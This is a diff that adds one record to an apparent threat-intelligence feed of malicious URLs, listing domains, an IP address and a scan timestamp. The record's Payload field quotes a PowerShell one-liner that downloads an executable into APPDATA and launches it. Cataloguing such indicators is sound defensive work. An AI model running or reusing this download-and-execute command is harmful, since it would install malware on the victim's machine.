@@ -1,1 +1,26 @@
-[]
+[
+  {
+    "UrlDomain": "bankruptcyattorney4u.com",
+    "DeliveryUrl": [
+      "woodland-furniture.com"
+    ],
+    "PayloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "IP": [
+      "162.244.93.14"
+    ],
+    "Related": [
+      {
+        "Value": "iture.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
+    "ResolvedDownloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "ReportId": "cmxjq2lz506vk0omlgyng8jch",
+    "ScannedAt": "2026-12-12T01:14:36.172000+00:00"
+  }
+]
